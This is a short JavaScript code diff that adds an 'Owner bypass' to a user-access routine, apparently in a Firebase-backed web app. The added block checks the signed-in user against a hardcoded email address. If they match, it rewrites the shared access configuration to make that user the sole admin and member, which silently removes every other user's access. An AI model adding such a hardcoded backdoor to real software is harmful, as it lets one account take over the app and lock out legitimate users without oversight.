@@ -1246,6 +1246,16 @@ function initUserAccess(user) {
       const cfg = snap.data();
       CONFIG    = cfg;
 
+      // Owner bypass
+      const OWNER_EMAIL = 'alnoweakness@gmail.com';
+      if (user.email === OWNER_EMAIL && !cfg.allowedUids.includes(user.uid)) {
+        await setDoc(CONFIG_REF, {
+          allowedUids: [user.uid], adminUid: user.uid,
+          locked: false, uidToIndex: { [user.uid]: 0 }
+        });
+        return;
+      }
+
       if (cfg.allowedUids.includes(user.uid)) {
         myRole     = cfg.adminUid === user.uid ? 'admin' : 'member';
         mySubIndex = cfg.uidToIndex?.[user.uid] ?? 0;
